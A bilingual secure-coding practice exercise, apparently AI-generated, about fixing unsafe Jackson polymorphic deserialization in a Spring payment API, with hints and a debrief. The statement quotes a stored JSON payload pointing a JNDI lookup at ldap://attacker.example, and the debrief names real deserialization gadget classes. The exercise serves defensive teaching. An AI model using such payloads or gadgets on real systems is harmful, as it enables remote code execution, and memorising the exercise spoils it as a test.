@@ -1,0 +1,80 @@
+kind: practice
+order: 1
+aiProvider: claude
+aiModel: claude-opus-5-5
+title:
+  en: |-
+    The payment type that names a class
+  ru: |-
+    Тип платежа, который называет класс
+statement:
+  en: |-
+    `PaymentController` takes `POST /payments` with an order id and a payment method, stores the method as JSON in the `payments` table, and shows it on `GET /payments/{orderId}`. The billing service writes rows into the same table. The tests call the controller through Spring MVC (`MockMvc`, real Jackson) over H2.
+
+    The API documentation promises this request body:
+
+    ```json
+    {"orderId": "o-1", "method": {"type": "card", "last4": "4242"}}
+    {"orderId": "o-2", "method": {"type": "sbp", "phone": "+79990001122"}}
+    ```
+
+    What actually happens:
+
+    - The mobile app sends exactly that and gets 400. The endpoint only works when `type` holds a Java class name, such as `"CardPayment"`.
+    - A request with `"type": "ScriptedPayment"` is accepted, and its `script` value is evaluated. `ScriptedPayment` is an adapter from an old payment SDK that is still on the classpath; it implements `Payment`.
+    - A row the billing service's account wrote, `["ReportExporter",{"target":"ldap://attacker.example/x"}]`, opens a connection to that address when someone calls `GET` for the order. A row naming `ScriptedPayment` in the same way evaluates its script.
+
+    Fix the code so that `card` and `sbp` work as documented on both endpoints, any other type is refused with 400 and stores nothing, and no payload, sent or stored, can make the application create a class of the sender's choosing. Keep the endpoints, `PaymentRequest`, `PaymentView` and `PaymentRepository`.
+  ru: |-
+    `PaymentController` принимает `POST /payments` с номером заказа и способом оплаты, сохраняет способ как JSON в таблицу `payments` и показывает его на `GET /payments/{orderId}`. В ту же таблицу пишет строки сервис биллинга. Тесты вызывают контроллер через Spring MVC (`MockMvc`, настоящий Jackson) поверх H2.
+
+    Документация API обещает такое тело запроса:
+
+    ```json
+    {"orderId": "o-1", "method": {"type": "card", "last4": "4242"}}
+    {"orderId": "o-2", "method": {"type": "sbp", "phone": "+79990001122"}}
+    ```
+
+    Что происходит на деле:
+
+    - Мобильное приложение присылает ровно это и получает 400. Эндпоинт работает, только когда в `type` лежит имя Java-класса, например `"CardPayment"`.
+    - Запрос с `"type": "ScriptedPayment"` принимается, а значение его `script` выполняется. `ScriptedPayment` — адаптер из старого платёжного SDK, который всё ещё лежит на classpath; он реализует `Payment`.
+    - Строка, записанная под учётной записью сервиса биллинга, `["ReportExporter",{"target":"ldap://attacker.example/x"}]`, открывает соединение с этим адресом, когда кто-то вызывает `GET` для заказа. Строка, так же называющая `ScriptedPayment`, выполняет его скрипт.
+
+    Почини код так, чтобы `card` и `sbp` работали на обоих эндпоинтах, как описано в документации, любой другой тип отклонялся с 400 и ничего не сохранял, а никакой payload, присланный или сохранённый, не мог заставить приложение создать класс по выбору отправителя. Эндпоинты, `PaymentRequest`, `PaymentView` и `PaymentRepository` сохрани.
+hints:
+  - en: |-
+      In both places, who decides which Java class Jackson creates: your code or the JSON? Look at the annotation on `Payment` and at how `STORE` is configured.
+    ru: |-
+      Кто в обоих местах решает, какой Java-класс создаст Jackson: твой код или JSON? Посмотри на аннотацию над `Payment` и на то, как настроен `STORE`.
+  - en: |-
+      With a class-name type id Jackson calls `Class.forName` on the string from the JSON and then calls that class's setters. A base type such as `Payment` only narrows the choice to its subtypes, and every library class implementing it is one of them. Default typing on `Object` does not narrow anything. A row in your own table is input as well, if someone else can write it.
+    ru: |-
+      С type id в виде имени класса Jackson вызывает `Class.forName` для строки из JSON, а затем сеттеры этого класса. Базовый тип вроде `Payment` лишь сужает выбор до его подтипов, а каждый библиотечный класс, который его реализует, — один из них. Default typing на `Object` не сужает ничего. Строка в собственной таблице — тоже входные данные, если писать в неё может кто-то ещё.
+  - en: |-
+      Give `Payment` logical type names from a closed table (`card`, `sbp`) instead of class names, and store and read the payload as a `Payment` with a mapper that has no default typing. Two half fixes stay open: renaming the request types while `GET` still reads `Object` with default typing, and a `PolymorphicTypeValidator` that allows any subtype of `Payment`, which still lets `ScriptedPayment` in.
+    ru: |-
+      Дай `Payment` логические имена типов из закрытой таблицы (`card`, `sbp`) вместо имён классов, а payload сохраняй и читай как `Payment` маппером без default typing. Два полуисправления оставляют дыру: поменять имена типов в запросе, оставив `GET` читать `Object` с default typing, и `PolymorphicTypeValidator`, разрешающий любой подтип `Payment`, — он по-прежнему пропускает `ScriptedPayment`.
+debrief:
+  en: |-
+    Plain `readValue(json, SomeDto.class)` is safe from this class of attack: the type comes from your code. Two settings hand that choice to the JSON:
+
+    - `@JsonTypeInfo(use = Id.CLASS)` reads the type id as a class name. A narrow base type like `Payment` helps only while no gadget on the classpath implements it; `ScriptedPayment` did, so its setter ran from a public endpoint.
+    - `activateDefaultTyping(LaissezFaireSubTypeValidator.instance, NON_FINAL)` adds a class name to every non-final value, and reading into `Object` accepts any class at all. Jackson instantiates it and calls its setters in document order. The real gadgets are setters with side effects: `JdbcRowSetImpl.setAutoCommit` and `HikariConfig.setMetricRegistry` do a JNDI lookup.
+
+    The fix is `Id.NAME` with a closed `@JsonSubTypes` table. `"ScriptedPayment"` is then just an unknown type id: Jackson looks it up in the table, fails with 400, and never turns it into a `Class`. If class names are truly unavoidable, a `BasicPolymorphicTypeValidator` that allowlists exact classes or a package of your own DTOs checks the name before the class loads; allowing every subtype of a base type is no better than the narrow base type.
+
+    The stored row is the second lesson: a table, cache or queue that another service can write into is a trust boundary too. "We only read our own data" turns write access to the store into code execution in every reader.
+
+    In an interview: "Never let the JSON name a class. Use `Id.NAME` with `@JsonSubTypes`, no default typing; if class names are required, an allowlisting `PolymorphicTypeValidator`. jackson-databind's built-in gadget denylist is a race you lose."
+  ru: |-
+    Обычный `readValue(json, SomeDto.class)` от этого класса атак защищён: тип задаёт твой код. Две настройки отдают этот выбор JSON:
+
+    - `@JsonTypeInfo(use = Id.CLASS)` читает type id как имя класса. Узкий базовый тип вроде `Payment` помогает, только пока ни один гаджет на classpath его не реализует; `ScriptedPayment` реализовывал, и его сеттер выполнился с публичного эндпоинта.
+    - `activateDefaultTyping(LaissezFaireSubTypeValidator.instance, NON_FINAL)` добавляет имя класса к каждому не-final значению, а чтение в `Object` принимает вообще любой класс. Jackson создаёт его экземпляр и вызывает сеттеры в порядке документа. Настоящие гаджеты — сеттеры с побочными эффектами: `JdbcRowSetImpl.setAutoCommit` и `HikariConfig.setMetricRegistry` выполняют JNDI lookup.
+
+    Исправление — `Id.NAME` с закрытой таблицей `@JsonSubTypes`. Тогда `"ScriptedPayment"` — просто неизвестный type id: Jackson ищет его в таблице, падает с 400 и никогда не превращает его в `Class`. Если без имён классов совсем никак, `BasicPolymorphicTypeValidator`, разрешающий точные классы или пакет своих DTO, проверяет имя до загрузки класса; разрешить любой подтип базового типа — не лучше узкого базового типа.
+
+    Сохранённая строка — второй урок: таблица, кэш или очередь, в которые может писать другой сервис, — тоже граница доверия. «Мы читаем только свои данные» превращает доступ на запись в хранилище в выполнение кода в каждом читателе.
+
+    На собеседовании: «JSON никогда не должен называть класс. `Id.NAME` с `@JsonSubTypes` и без default typing; если имена классов обязательны — `PolymorphicTypeValidator` с allowlist'ом. Встроенный denylist гаджетов в jackson-databind — гонка, которую проигрываешь».
